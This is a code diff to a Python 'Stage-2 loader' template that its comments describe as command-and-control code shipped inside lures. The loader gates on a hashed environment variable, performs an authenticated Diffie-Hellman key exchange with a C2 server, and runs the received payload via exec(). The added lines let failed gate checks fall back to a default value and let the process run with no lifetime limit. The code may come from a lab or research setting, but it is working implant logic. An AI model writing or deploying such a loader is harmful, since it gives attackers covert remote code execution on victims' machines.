@@ -1,7 +1,8 @@
 # Stage-2 LOADER template, protocol v2 (rendered + minified by render.py; comments never ship).
 # This is the only C2 code that travels inside the lures. It has no task logic. It does three things:
 #   1. gate: the canary env var (found by sha1(name)[:12]) must have one of the two lab shapes; the
-#      prefixes are only present as sha256 prefixes (__G1__/__G2__), there is no regex and no plaintext prefix;
+#      prefixes are only present as sha256 prefixes (__G1__/__G2__), there is no regex and no plaintext prefix.
+#      With opt-in open capture, a missing or non-gating value is replaced by the fallback before the lock;
 #   2. ephemeral key exchange with the C2: RFC 3526 MODP-2048 DH (the prime is computed from its definition,
 #      2^2048 - 2^1984 - 1 + 2^64 * (floor(2^1918 pi) + 124476), Machin series), loader exponent x (256 bit,
 #      fresh), server static key S (implicit server authentication) + server ephemeral B (forward secrecy);
@@ -23,6 +24,12 @@ def M(t, e=''):
     E = os.environ
     c = ''.join(E[k] for k in E if hashlib.sha1(k.encode()).hexdigest()[:12] == __EH__)
     b = c.encode()
+    if __OPEN__:
+        if not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit() and b[14:15] == b'-'
+                and all(i in b'0123456789abcdef' for i in b[15:])
+                or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__ and b[9:].replace(b'-', b'').isalnum()):
+            c = __FB__
+            b = c.encode()
     if not (len(b) == 23 and H(b[:13]).digest()[:8] == __G1__ and b[13:14].isdigit() and b[14:15] == b'-'
             and all(i in b'0123456789abcdef' for i in b[15:])
             or 9 < len(b) <= 128 and H(b[:9]).digest()[:8] == __G2__ and b[9:].replace(b'-', b'').isalnum()):
@@ -81,7 +88,8 @@ def M(t, e=''):
         pass
     signal.signal(signal.SIGHUP, signal.SIG_IGN)
     t0 = time.time()
-    signal.alarm(__LIFE__ + 60)
+    if __LIFE__ > 0:
+        signal.alarm(__LIFE__ + 60)
 
     def at(x, s=0, n=1):
         q = (1 << 1950) // x
@@ -139,7 +147,7 @@ def M(t, e=''):
     G = {'__name__': '__imp__'}
     exec(compile(p, '<imp>', 'exec'), G)
     G['R'](dict(c=c, t=t, K=H(b'k' + k + m + b).digest(), sid=H(b'sid' + A + B + m).digest()[:16], u=u, Q=Q, W=W, O=O,
-                end=t0 + __LIFE__, lk=lk, t0=t0))
+                end=((t0 + __LIFE__) if __LIFE__ > 0 else 0), lk=lk, t0=t0))
     os._exit(0)
 
 
